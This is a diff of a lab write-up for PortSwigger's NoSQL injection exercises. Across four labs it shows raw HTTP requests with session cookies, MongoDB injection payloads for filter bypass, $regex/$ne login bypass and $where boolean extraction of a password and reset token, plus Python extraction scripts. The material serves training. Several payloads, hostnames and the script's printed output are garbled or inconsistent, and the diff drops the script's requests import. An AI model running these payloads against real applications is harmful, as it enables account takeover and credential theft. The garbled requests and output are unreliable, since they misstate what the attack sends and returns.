@@ -1,62 +1,99 @@
-# NoSQL Injection — PortSwigger Web Security Academy
+# NoSQL Injection  PortSwigger Web Security Academy
 
-![nosql-injection](images/overview/nosql-injection.png)
+![NoSQL Injection](images/overview/nosql-injection.png)
 
 ﷽
 
 ## Concept
 
-In SQL's world a query is a sentence you break out of. In MongoDB's world a query is a shape — an object with keys and operators nestled inside it. Apps that pour request data straight into that shape are not handing you a string with a hole in it; they are handing you the mold itself, and the database obligingly obeys whatever structure you pour in.
+NoSQL injection is a vulnerability where attacker-controlled data is used to construct NoSQL queries without proper sanitization. Unlike SQL injection which breaks out of a string, NoSQL injection manipulates the query structure itself (the "mold") using operator objects such as `$ne`, `$regex`, `$where`, and boolean conditions like `&&` / `||`. Consequences include authentication bypass, data extraction, and arbitrary code execution via `$where`.
 
-- **Syntax injection** is the SQLi cousin: a `'` slips out of the query string, `+` rides along encoded as `%2b` so it is not swallowed as a space, and boolean probes (`&&` / `||`) confirm something is listening.
-- **Operator injection** skips the breakout entirely. Where the app expects a plain value, JSON lets you offer an instruction instead — `{"$ne": null}` does not compare the password, it declares "anything but empty," and login checks built on equality quietly dissolve.
-- **Extraction** follows the same patient rhythm as blind SQLi anywhere: fence the length in first, then walk the password one character at a time, by boolean oracle, `$regex` anchors, or `$where` comparisons.
-- **Fix:** typed, parameterized queries; operator objects refused at the border; schema validation on everything the user sends. String-built queries are an engraved invitation.
+Prevention involves typed/parameterized queries, rejecting operator objects at the border, schema validation on user input, and avoiding string-built queries.
 
 ---
 
 <details>
 <summary>1. Detecting NoSQL injection</summary>
 
-**What I did:**
-
-1. Open the lab and select the **Gifts** category.
-2. Send `/filter?category=Gifts` to **Repeater**.
-3. `category=Gifts'` → error response.
-4. `category=Gifts'+'` → still error. URL-encode as `category=Gifts'%2b'` → normal page.
-5. `category=Gifts' && 0 && 'x` (false) then `category=Gifts' && 1 && 'x` (true).
-6. Override the filter with `category=Gifts'||1||'`.
-7. All products (including unreleased) are displayed.
-
-**Why it worked:** A `'` breaks the MongoDB query string. With `+` URL-encoded as `%2b`, the condition `'||1||'` is always true, so the category filter is overridden and unreleased products are shown.
-
 **Screenshots:**
 
 ![Lab open](images/01-detecting-nosql-injection/01-open.png)
+![Shop - Gifts category filter](images/01-detecting-nosql-injection/02-open-gift-parameter.png)
+![Burp - send /filter request to Repeater](images/01-detecting-nosql-injection/03-send-to-repeater.png)
+![Repeater - test single quote (category=Gifts')](images/01-detecting-nosql-injection/04-test-single-quote.png)
+![Repeater - test '+' comment (category=Gifts'+')](images/01-detecting-nosql-injection/05-test-plus-comment.png)
+![Repeater - URL-encode '+' as %2b](images/01-detecting-nosql-injection/06-url-encode-plus.png)
+![Repeater - false boolean condition (' && 0 && 'x)](images/01-detecting-nosql-injection/07-false-boolean-condition.png)
+![Repeater - URL-encode the boolean payload](images/01-detecting-nosql-injection/08-url-encode-payload.png)
+![Repeater - true boolean condition returns results](images/01-detecting-nosql-injection/09-true-boolean-condition.png)
+![Repeater - always-true payload ('||1||')](images/01-detecting-nosql-injection/10-always-true-payload.png)
+![Burp - open response in browser](images/01-detecting-nosql-injection/11-open-response-in-browser.png)
+![Burp - copy response URL to browser](images/01-detecting-nosql-injection/12-copy-response-url.png)
+![All products displayed](images/01-detecting-nosql-injection/13-completed.png)
 
-![Shop — Gifts category filter](images/01-detecting-nosql-injection/02-open-gift-parameter.png)
+The product category filter (`/filter?category=Gifts`) is powered by MongoDB. Testing a single quote causes a JavaScript interpreter failure:
 
-![Burp — send /filter request to Repeater](images/01-detecting-nosql-injection/03-send-to-repeater.png)
+```http
+GET /filter?category=Gifts' HTTP/2
+Host: 0ab8009b0320dd7de0db1c65003b00fd.web-security-academy.net
+Cookie: session=0U3Ate3UDskcx6ZZKOULNSZGSPmxhILT
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: text/html, application/xhtml+xml, application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Referer: https://0ab8009b0320dd7de0db1c65003b00fd.web-security-academy.net/
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
+```
 
-![Repeater — test single quote (category=Gifts')](images/01-detecting-nosql-injection/04-test-single-quote.png)
+Response:
 
-![Repeater — test '+' comment (category=Gifts'+')](images/01-detecting-nosql-injection/05-test-plus-comment.png)
+```
+Command failed with error 139 (JSInterpreterFailure): SyntaxError: unterminated string literal
+```
 
-![Repeater — URL-encode '+' as %2b](images/01-detecting-nosql-injection/06-url-encode-plus.png)
+Testing `'+'` still errors. URL-encoding `+` as `%2b` restores a normal response:
 
-![Repeater — false boolean condition (' && 0 && 'x)](images/01-detecting-nosql-injection/07-false-boolean-condition.png)
+```http
+GET /filter?category=Gifts'%2b' HTTP/2
+Host: 0ab8009b0320dd7de0db1c65003b00fd.web-security-academy.net
+Cookie: session=0U3Ate3UDskcx6ZZKOULNSZGSPmxhILT
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+```
 
-![Repeater — URL-encode the boolean payload](images/01-detecting-nosql-injection/08-url-encode-payload.png)
+Boolean probe with false condition `&& 0 &&`:
 
-![Repeater — true boolean condition returns results](images/01-detecting-nosql-injection/09-true-boolean-condition.png)
+```http
+GET /filter?category=Gifts'&&0&&'x HTTP/2
+Host: 0ab8009b0320dd7de0db1c65003b00fd.web-security-academy.net
+Cookie: session=0U3Ate3UDskcx6ZZKOULNSZGSPmxhILT
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+```
 
-![Repeater — always-true payload ('||1||')](images/01-detecting-nosql-injection/10-always-true-payload.png)
+Boolean probe with true condition `&& 1 &&` returns results:
 
-![Burp — open response in browser](images/01-detecting-nosql-injection/11-open-response-in-browser.png)
+```http
+GET /filter?category=Gifts'&&1&&'x HTTP/2
+Host: 0ab8009b0320dd7de0db1c65003b00fd.web-security-academy.net
+Cookie: session=0U3Ate3UDskcx6ZZKOULNSZGSPmxhILT
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+```
 
-![Burp — copy response URL to browser](images/01-detecting-nosql-injection/12-copy-response-url.png)
+Always-true override payload `||1||`:
 
-![all products displayed](images/01-detecting-nosql-injection/13-completed.png)
+```http
+GET /filter?category=Gifts'||1||' HTTP/2
+Host: 0ab8009b0320dd7de0db1c65003b00fd.web-security-academy.net
+Cookie: session=0U3Ate3UDskcx6ZZKOULNSZGSPmxhILT
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+```
+
+The response displays all products, including unreleased items.
 
 </details>
 
@@ -65,38 +102,140 @@ In SQL's world a query is a sentence you break out of. In MongoDB's world a quer
 <details>
 <summary>2. Exploiting NoSQL operator injection to bypass authentication</summary>
 
-**What I did:**
-
-1. Log in as `wiener:peter`, send `POST /login` to **Repeater**.
-2. Body: `{"username":"wiener","password":"peter"}`.
-3. Inject operators: `{"username":{"$regex":"w"},"password":{"$ne":""}}` → `Location: /my-account?id=wiener`.
-4. Target admin: `{"username":{"$regex":"ad"},"password":{"$ne":""}}`.
-5. Right-click response → **Show response in browser**.
-6. Logged in as `administrator`.
-
-**Why it worked:** The JSON login body accepts operator objects instead of plain strings: `$regex` matches a username prefix and `$ne` matches any password value, so authentication succeeds without knowing the password.
-
 **Screenshots:**
 
 ![Lab open](images/02-exploiting-nosql-operator-injection-bypass-authentication/01-open.png)
+![My Account - logged in as wiener](images/02-exploiting-nosql-operator-injection-bypass-authentication/02-login-as-wiener.png)
+![Burp - send login request to Repeater](images/02-exploiting-nosql-operator-injection-bypass-authentication/03-send-login-to-repeater.png)
+![Repeater - login response Location shows wiener](images/02-exploiting-nosql-operator-injection-bypass-authentication/04-response-location-wiener.png)
+![Repeater - $regex 'w' + $ne matches wiener](images/02-exploiting-nosql-operator-injection-bypass-authentication/05-regex-w-ne-returns-wiener.png)
+![Repeater - $regex 'a' returns unexpected records](images/02-exploiting-nosql-operator-injection-bypass-authentication/06-regex-a-unexpected-records.png)
+![Repeater - $regex 'ad' returns administrator](images/02-exploiting-nosql-operator-injection-bypass-authentication/07-regex-ad-returns-admin.png)
+![Repeater - redirect response for admin session](images/02-exploiting-nosql-operator-injection-bypass-authentication/08-response-redirect-admin.png)
+![Burp - show response in browser](images/02-exploiting-nosql-operator-injection-bypass-authentication/09-open-response-in-browser.png)
+![Logged in as administrator](images/02-exploiting-nosql-operator-injection-bypass-authentication/10-completed-admin-login.png)
 
-![My Account — logged in as wiener](images/02-exploiting-nosql-operator-injection-bypass-authentication/02-login-as-wiener.png)
+Normal login request:
 
-![Burp — send login request to Repeater](images/02-exploiting-nosql-operator-injection-bypass-authentication/03-send-login-to-repeater.png)
+```http
+POST /login HTTP/1.1
+Host: 0a4a00290429daf383419b0e00ed005a.web-security-academy.net
+Cookie: session=fo3TuTowwD4EkbAGPSMuaSVeVieE20
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: */*
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Referer: https://0a4a00290429daf383419b0e00ed005a.web-security-academy.net/Login
+Content-Type: application/json
+Content-Length: 40
+Origin: https://0a4a00290429daf383419b0e00ed005a.web-security-academy.net
+Sec-Fetch-Dest: empty
+Sec-Fetch-Mode: cors
+Sec-Fetch-Site: same-origin
+Priority: u=0
+Te: trailers
+Connection: keep-alive
 
-![Repeater — login response Location shows wiener](images/02-exploiting-nosql-operator-injection-bypass-authentication/04-response-location-wiener.png)
+{"username":"wiener","password":"peter"}
+```
 
-![Repeater — $regex 'w' + $ne matches wiener](images/02-exploiting-nosql-operator-injection-bypass-authentication/05-regex-w-ne-returns-wiener.png)
+Response:
 
-![Repeater — $regex 'a' returns unexpected records](images/02-exploiting-nosql-operator-injection-bypass-authentication/06-regex-a-unexpected-records.png)
+```
+HTTP/2 302 Found
+Location: /my-account?id=wiener
+Set-Cookie: session=i807VUWeWustRCKIPEq46LthhSINZnJt; Secure; HttpOnly; SameSite=None
+X-Frame-Options: SAMEORIGIN
+Content-Length: 0
+```
 
-![Repeater — $regex 'ad' returns administrator](images/02-exploiting-nosql-operator-injection-bypass-authentication/07-regex-ad-returns-admin.png)
+Injecting operator objects into the JSON body:
 
-![Repeater — redirect response for admin session](images/02-exploiting-nosql-operator-injection-bypass-authentication/08-response-redirect-admin.png)
+```http
+POST /login HTTP/2
+Host: 0a73003a044cc64c8a30178200a700d1.web-security-academy.net
+Cookie: session=fo3TuTowwO4EkbAGPSMuaSVeViejE20
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: */*
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Referer: https://0a4a00290420dat383419b0e00ed005a.web-security-academy.net/Login
+Content-Type: application/json
+Content-Length: 49
+Origin: https://0a4a00290420dat383419b0e00ed005a.web-security-academy.net
+Sec-Fetch-Dest: empty
+Sec-Fetch-Mode: cors
+Sec-Fetch-Site: same-origin
+Priority: u=0
+Te: trailers
 
-![Burp — show response in browser](images/02-exploiting-nosql-operator-injection-bypass-authentication/09-open-response-in-browser.png)
+{"username":{"$regex":"w"},"password":{"$ne":""}}
+```
 
-![logged in as administrator](images/02-exploiting-nosql-operator-injection-bypass-authentication/10-completed-admin-login.png)
+Response:
+
+```
+HTTP/2 302 Found
+Location: /my-account?id=wiener
+```
+
+Testing `$regex` with `a` returns unexpected records (Query returned unexpected number of records):
+
+```http
+POST /login HTTP/2
+Host: 0a73003a044cc64c8a30178200a700d1.web-security-academy.net
+Cookie: session=fo3TuTowwO4EkbAGPSMuaSVeViejE20
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: */*
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Referer: https://0a4a00290420dat383419b0e00ed005a.web-security-academy.net/Login
+Content-Type: application/json
+Content-Length: 49
+Origin: https://0a4a00290420dat383419b0e00ed005a.web-security-academy.net
+Sec-Fetch-Dest: empty
+Sec-Fetch-Mode: cors
+Sec-Fetch-Site: same-origin
+Priority: u=0
+Te: trailers
+
+{"username":{"$regex":"a"},"password":{"$ne":""}}
+```
+
+Testing `$regex` with `ad` returns administrator:
+
+```http
+POST /login HTTP/2
+Host: 0a73003a044cc64c8a30178200a700d1.web-security-academy.net
+Cookie: session=fo3TuTowwO4EkbAGPSMuaSVeViejE20
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: */*
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Referer: https://0a4a00290420dat383419b0e00ed005a.web-security-academy.net/Login
+Content-Type: application/json
+Content-Length: 50
+Origin: https://0a4a00290420dat383419b0e00ed005a.web-security-academy.net
+Sec-Fetch-Dest: empty
+Sec-Fetch-Mode: cors
+Sec-Fetch-Site: same-origin
+Priority: u=0
+Te: trailers
+
+{"username":{"$regex":"ad"},"password":{"$ne":""}}
+```
+
+Response:
+
+```
+HTTP/2 302 Found
+Location: /my-account?id=adminobtmgyqt
+Set-Cookie: session=AadcullvuzhMzL1uRLErGOcBoUizcegT; Secure; HttpOnly; SameSite=None
+X-Frame-Options: SAMEORIGIN
+Content-Length: 0
+```
+
+The application is now logged in as the administrator user.
 
 </details>
 
@@ -105,29 +244,190 @@ In SQL's world a query is a sentence you break out of. In MongoDB's world a quer
 <details>
 <summary>3. Exploiting NoSQL injection to extract data</summary>
 
-**What I did:**
+**Screenshots:**
 
-1. Log in as `wiener:peter`, open **My account**, send the user lookup to **Repeater**.
-2. Set `user=administrator` to see the leaked role.
-3. `user=administrator'` → error.`user=administrator'%2b'` → normal.
-4. Length: `user=administrator'+%26%26+this.password.length+>+1+||+'a'%3d%3d'b` (true), `>+8` (false) → length 8.
-5. Chars: `user=administrator'+%26%26+this.password[0]%3d%3d'w+||+'a'%3d%3d'b` → `w`, then `[1]=l`, `[2]=n`, `[3]=p`, `[4]=q`, `[5]=p`, `[6]=h`, `[7]=m`.
-6. Password = `wlnpqphm`.
-7. Log in as `administrator`.
+![Lab open](images/03-exploiting-nosql-injection-extract-data/01-open.png)
+![My Account - logged in as wiener](images/03-exploiting-nosql-injection-extract-data/02-login-wiener-my-account.png)
+![Burp - user lookup request for wiener](images/03-exploiting-nosql-injection-extract-data/03-user-lookup-wiener-request.png)
+![Repeater - lookup administrator returns user details](images/03-exploiting-nosql-injection-extract-data/04-lookup-administrator-response.png)
+![Repeater - single quote causes error](images/03-exploiting-nosql-injection-extract-data/05-single-quote-error.png)
+![Repeater - URL-encoded '+' restores valid response](images/03-exploiting-nosql-injection-extract-data/06-url-encoded-plus-bypass.png)
+![Repeater - false boolean condition returns no user](images/03-exploiting-nosql-injection-extract-data/07-false-boolean-condition.png)
+![Repeater - true boolean condition returns administrator](images/03-exploiting-nosql-injection-extract-data/08-true-boolean-condition.png)
+![Repeater - test password length > 1](images/03-exploiting-nosql-injection-extract-data/09-password-length-greater-than-1.png)
+![Intruder - Sniper setup for password length](images/03-exploiting-nosql-injection-extract-data/10-intruder-password-length-setup.png)
+![Intruder - password length results](images/03-exploiting-nosql-injection-extract-data/11-intruder-password-length-results.png)
+![Intruder - password length match response](images/03-exploiting-nosql-injection-extract-data/12-password-length-match-response.png)
+![Intruder - password length no-match response](images/03-exploiting-nosql-injection-extract-data/13-password-length-no-match-response.png)
+![Repeater - test password character at index 0](images/03-exploiting-nosql-injection-extract-data/14-test-password-char-index-0.png)
+![Intruder - Cluster bomb positions](images/03-exploiting-nosql-injection-extract-data/15-cluster-bomb-positions.png)
+![Intruder - Cluster bomb charset payload](images/03-exploiting-nosql-injection-extract-data/16-cluster-bomb-charset-payload.png)
+![Intruder - select Cluster bomb attack type](images/03-exploiting-nosql-injection-extract-data/17-select-cluster-bomb-attack.png)
+![Python - extraction script (part 1)](images/03-exploiting-nosql-injection-extract-data/18-python-extraction-script.png)
+![Python - extraction script (part 2)](images/03-exploiting-nosql-injection-extract-data/19-python-extraction-script-part-2.png)
+![Python - script output extracts password](images/03-exploiting-nosql-injection-extract-data/20-python-script-output-password.png)
+![Intruder - character extraction results](images/03-exploiting-nosql-injection-extract-data/21-intruder-char-extraction-results.png)
+![Login - as administrator](images/03-exploiting-nosql-injection-extract-data/22-login-as-administrator.png)
+![Logged in as administrator](images/03-exploiting-nosql-injection-extract-data/23-completed-administrator.png)
 
-**Why it worked:** The lookup response changes depending on a true/false JavaScript condition (`this.password[N]=='x'`), giving a boolean oracle to extract the password length first, then each character.
+Normal lookup:
 
-**Code — Python (`exploit-nosql-injection-to-extract-data.py`):**
+```http
+GET /user/lookup?user=administrator HTTP/2
+Host: 0aa3005c03c734b880a20d92003c00a6.web-security-academy.net
+Cookie: session=jVLFPXami sFk1ta2aucc9ZHObRcHyxYw
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: */*
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Referer: https://0aa3005c03c734b880a20d92003c00a6.web-security-academy.net/my-account?id=wiener
+Sec-Fetch-Dest: empty
+Sec-Fetch-Mode: cors
+Sec-Fetch-Site: same-origin
+Priority: u=4
+Te: trailers
+```
+
+Response:
+
+```json
+{
+  "username": "administrator",
+  "email": "admin@normal-user.net",
+  "role": "administrator"
+}
+```
+
+Single quote causes an error:
+
+```http
+GET /user/lookup?user=administrator' HTTP/2
+Host: 0aa3005c03c734b880a20d92003c00a6.web-security-academy.net
+Cookie: session=jVLFPXami sFk1ta2aucc9ZHObRcHyxYw
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+```
+
+Response:
+
+```
+Command failed with error 139 (JSInterpreterFailure): SyntaxError: unterminated string literal
+```
+
+URL-encoding `+` as `%2b` restores a valid response:
+
+```http
+GET /user/lookup?user=administrator'%2b' HTTP/2
+Host: 0aa3005c03c734b880a20d92003c00a6.web-security-academy.net
+Cookie: session=jVLFPXami sFk1ta2aucc9ZHObRcHyxYw
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+```
+
+False boolean condition (`this.password.length > 1`):
+
+```http
+GET /user/lookup?user=administrator'+%26%26+this.password.length>+1+||+'a'=='b HTTP/2
+Host: 0aa3005c03c734b880a20d92003c00a6.web-security-academy.net
+Cookie: session=jVLFPXami sFk1ta2aucc9ZHObRcHyxYw
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+```
+
+Response:
+
+```json
+{"message":"Could not find user"}
+```
+
+True boolean condition returns administrator details:
+
+```http
+GET /user/lookup?user=administrator'+%26%26+'2!sad%ad'2 HTTP/2
+Host: 0aa3005c03c734b880a20d92003c00a6.web-security-academy.net
+Cookie: session=jVLFPXami sFk1ta2aucc9ZHObRcHyxYw
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+```
+
+Response:
+
+```json
+{
+  "username": "administrator",
+  "email": "admin@normal-user.net",
+  "role": "administrator"
+}
+```
+
+Password length probe (Intruder Sniper, numeric payloads 1–10):
+
+```http
+GET /user/lookup?user=administrator'+%26%26+this.password.length>+8+||+'a'==sad'ad'b HTTP/2
+Host: 0aa3005c03c734b880a20d92003c00a6.web-security-academy.net
+Cookie: session=jVLFPXami sFk1ta2aucc9ZHObRcHyxYw
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+```
+
+Match response (length 209 bytes → administrator details found):
+
+```http
+HTTP/2 200 OK
+Content-Type: application/json; charset=utf-8
+X-Frame-Options: SAMEORIGIN
+Content-Length: 96
+
+{
+  "username": "administrator",
+  "email": "admin@normal-user.net",
+  "role": "administrator"
+}
+```
+
+No-match response (length 151 bytes → "Could not find user"):
+
+```http
+HTTP/2 200 OK
+Content-Type: application/json; charset=utf-8
+X-Frame-Options: SAMEORIGIN
+Content-Length: 38
+
+{"message":"Could not find user"}
+```
+
+Password character probe at index 0:
+
+```http
+GET /user/lookup?user=administrator'+%26%26+this.password[0]%3d%3d'w+||+'a'=='b HTTP/2
+Host: 0aa3005c03c734b880a20d92003c00a6.web-security-academy.net
+Cookie: session=Fi366QGOq8168ec11A8dDonyBWZEpC4a
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: */*
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Referer: https://0aa3005c03c734b880a20d92003c00a6.web-security-academy.net/my-account?id=wiener
+Sec-Fetch-Dest: empty
+Sec-Fetch-Mode: cors
+Sec-Fetch-Site: same-origin
+Priority: u=4
+Te: trailers
+```
+
+Cluster bomb positions (password index 0–7) with charset payload (a–z, 0–9):
+
+```http
+GET /user/lookup?user=administrator'+%26%26+this.password[$0§]%3d%3d'$1§'+||+'a'=='b HTTP/2
+Host: 0aa3005c03c734b880a20d92003c00a6.web-security-academy.net
+Cookie: session=Fi366QGOq8168ec11A8dDonyBWZEpC4a
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+```
+
+Extraction script:
 
 ```python
-import requests
 import string
 import urllib.parse
 
 URL = "https://0aa3005c03c734b880a20d92003c00a6.web-security-academy.net/user/lookup"
 
 COOKIES = {
-    "session": "Fi366QGOq8168ec11A8dD0nyBWZEpC4a"
+    "session": "Fi366QGOq8168ec11A8dDonyBWZEpC4a"
 }
 
 HEADERS = {
@@ -180,53 +480,23 @@ if __name__ == "__main__":
     extract_password()
 ```
 
-**Screenshots:**
+Script output:
 
-![Lab open](images/03-exploiting-nosql-injection-extract-data/01-open.png)
+```
+Password Length: 8
+0: w
+1: wl
+2: win
+3: winp
+4: winpg
+5: winpgp
+6: wlnpgph
+7: wlnpgphm
 
-![My Account — logged in as wiener](images/03-exploiting-nosql-injection-extract-data/02-login-wiener-my-account.png)
+Password: wlnpqphm
+```
 
-![Burp — user lookup request for wiener](images/03-exploiting-nosql-injection-extract-data/03-user-lookup-wiener-request.png)
-
-![Repeater — lookup administrator returns user details](images/03-exploiting-nosql-injection-extract-data/04-lookup-administrator-response.png)
-
-![Repeater — single quote causes error](images/03-exploiting-nosql-injection-extract-data/05-single-quote-error.png)
-
-![Repeater — URL-encoded '+' restores valid response](images/03-exploiting-nosql-injection-extract-data/06-url-encoded-plus-bypass.png)
-
-![Repeater — false boolean condition returns no user](images/03-exploiting-nosql-injection-extract-data/07-false-boolean-condition.png)
-
-![Repeater — true boolean condition returns administrator](images/03-exploiting-nosql-injection-extract-data/08-true-boolean-condition.png)
-
-![Repeater — test password length > 1](images/03-exploiting-nosql-injection-extract-data/09-password-length-greater-than-1.png)
-
-![Intruder — Sniper setup for password length](images/03-exploiting-nosql-injection-extract-data/10-intruder-password-length-setup.png)
-
-![Intruder — password length results](images/03-exploiting-nosql-injection-extract-data/11-intruder-password-length-results.png)
-
-![Intruder — password length match response](images/03-exploiting-nosql-injection-extract-data/12-password-length-match-response.png)
-
-![Intruder — password length no-match response](images/03-exploiting-nosql-injection-extract-data/13-password-length-no-match-response.png)
-
-![Repeater — test password character at index 0](images/03-exploiting-nosql-injection-extract-data/14-test-password-char-index-0.png)
-
-![Intruder — Cluster bomb positions](images/03-exploiting-nosql-injection-extract-data/15-cluster-bomb-positions.png)
-
-![Intruder — Cluster bomb charset payload](images/03-exploiting-nosql-injection-extract-data/16-cluster-bomb-charset-payload.png)
-
-![Intruder — select Cluster bomb attack type](images/03-exploiting-nosql-injection-extract-data/17-select-cluster-bomb-attack.png)
-
-![Python — extraction script (part 1)](images/03-exploiting-nosql-injection-extract-data/18-python-extraction-script.png)
-
-![Python — extraction script (part 2)](images/03-exploiting-nosql-injection-extract-data/19-python-extraction-script-part-2.png)
-
-![Python — script output extracts password](images/03-exploiting-nosql-injection-extract-data/20-python-script-output-password.png)
-
-![Intruder — character extraction results](images/03-exploiting-nosql-injection-extract-data/21-intruder-char-extraction-results.png)
-
-![Login — as administrator](images/03-exploiting-nosql-injection-extract-data/22-login-as-administrator.png)
-
-![logged in as administrator](images/03-exploiting-nosql-injection-extract-data/23-completed-administrator.png)
+The administrator password is `wlnpqphm`.
 
 </details>
 
@@ -235,20 +505,103 @@ if __name__ == "__main__":
 <details>
 <summary>4. Exploiting NoSQL operator injection to extract unknown fields</summary>
 
-**What I did:**
+**Screenshots:**
 
-1. Send the `carlos` login to **Repeater**. Body `{"username":"carlos","password":{"$ne":"test"},"$where":"0"}` → `Invalid username or password`.
-2. `$where":"1"` → account locked (injection works).
-3. Enumerate keys with `Object.keys(this)[N].match(...)` → `_id`, `username`, `password`, `email`, `changePwd`.
-4. Brute-force the token: `this.changePwd.match('^.{N}a.*')` → `changePwd = c878182c04b6387f`.
-5. Open `/forgot-password?changePwd=c878182c04b6387f`, set a new password.
-6. Log in as `carlos`.
+![Lab open](images/04-exploiting-nosql-operator-injection-unknown-fields/01-open.png)
+![Burp - send carlos login to Repeater](images/04-exploiting-nosql-operator-injection-unknown-fields/02-send-login-carlos-repeater.png)
+![Repeater - $where false → invalid credentials](images/04-exploiting-nosql-operator-injection-unknown-fields/03-where-false-invalid-credentials.png)
+![Repeater - $where true → account locked](images/04-exploiting-nosql-operator-injection-unknown-fields/04-where-true-account-locked.png)
+![Forgot password - submit carlos](images/04-exploiting-nosql-operator-injection-unknown-fields/05-forgot-password-carlos.png)
+![Password reset - email confirmation](images/04-exploiting-nosql-operator-injection-unknown-fields/06-reset-email-confirmation.png)
+![Python - enumerate keys, extract changePwd token](images/04-exploiting-nosql-operator-injection-unknown-fields/07-enumerate-keys-extract-changepwd-token.png)
+![Burp - use changePwd token in forgot-password](images/04-exploiting-nosql-operator-injection-unknown-fields/08-use-changepwd-token-forgot-password.png)
+![Set new password - carlos](images/04-exploiting-nosql-operator-injection-unknown-fields/09-set-new-password-carlos.png)
+![Login - carlos with new password](images/04-exploiting-nosql-operator-injection-unknown-fields/10-login-carlos-new-password.png)
+![Logged in as carlos](images/04-exploiting-nosql-operator-injection-unknown-fields/11-completed-carlos.png)
 
-**Why it worked:** `$where` executes JavaScript for each document. `Object.keys(this)` reveals hidden fields such as `changePwd`, and boolean matching extracts the reset token character by character.
+Normal login as carlos:
 
-**Code — Python:**
+```http
+POST /login HTTP/1.1
+Host: 0a15008a04a7e85680728a1d00400087.web-security-academy.net
+Cookie: session=Jdhkvf2nzasPiGugmbSkaPBEsZjuS5Vj
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: */*
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Referer: https://0a15008a04a7e85680728a1d00400087.web-security-academy.net/Login
+Content-Type: application/json
+Content-Length: 44
+Origin: https://0a15008a04a7e85680728a1d00400087.web-security-academy.net
+Sec-Fetch-Dest: empty
+Sec-Fetch-Mode: cors
+Sec-Fetch-Site: same-origin
+Priority: u=0
+Te: trailers
+Connection: keep-alive
 
-`exploit-nosql-operator-injection-to-extract-unknown-fields-object-keys.py`:
+{"username":"carlos","password":"carlospass"}
+```
+
+Injecting `$where` with `"0"`:
+
+```http
+POST /login HTTP/2
+Host: 0a15008a04a7e85680728a1d00400087.web-security-academy.net
+Cookie: session=Jdhkvf2nzasPiGugmbSkaPBEsZjuS5Vj
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: */*
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Referer: https://0a15008a04a7e85680728a1d00400087.web-security-academy.net/Login
+Content-Type: application/json
+Content-Length: 61
+Origin: https://0a15008a04a7e85680728a1d00400087.web-security-academy.net
+Sec-Fetch-Dest: empty
+Sec-Fetch-Mode: cors
+Sec-Fetch-Site: same-origin
+Priority: u=0
+Te: trailers
+
+{
+  "username":"carlos",
+  "password":{"$ne":"test"},
+  "$where":"0"
+}
+```
+
+Response: "Invalid username or password".
+
+Injecting `$where` with `"1"`:
+
+```http
+POST /login HTTP/2
+Host: 0a15008a04a7e85680728a1d00400087.web-security-academy.net
+Cookie: session=Jdhkvf2nzasPiGugmbSkaPBEsZjuS5Vj
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+Accept: */*
+Accept-Language: en-US,en;q=0.9
+Accept-Encoding: gzip, deflate, br
+Referer: https://0a15008a04a7e85680728a1d00400087.web-security-academy.net/Login
+Content-Type: application/json
+Content-Length: 61
+Origin: https://0a15008a04a7e85680728a1d00400087.web-security-academy.net
+Sec-Fetch-Dest: empty
+Sec-Fetch-Mode: cors
+Sec-Fetch-Site: same-origin
+Priority: u=0
+Te: trailers
+
+{
+  "username":"carlos",
+  "password":{"$ne":"test"},
+  "$where":"1"
+}
+```
+
+Response: "Account locked: please reset your password".
+
+Python script to enumerate keys:
 
 ```python
 #!/usr/bin/env python3
@@ -293,7 +646,18 @@ for idx in range(6):
     print(f"\rkey[{idx}] = {name or '-'}")
 ```
 
-`exploit-nosql-operator-injection-to-extract-unknown-fields-length-hidden-token.py`:
+Key enumeration output:
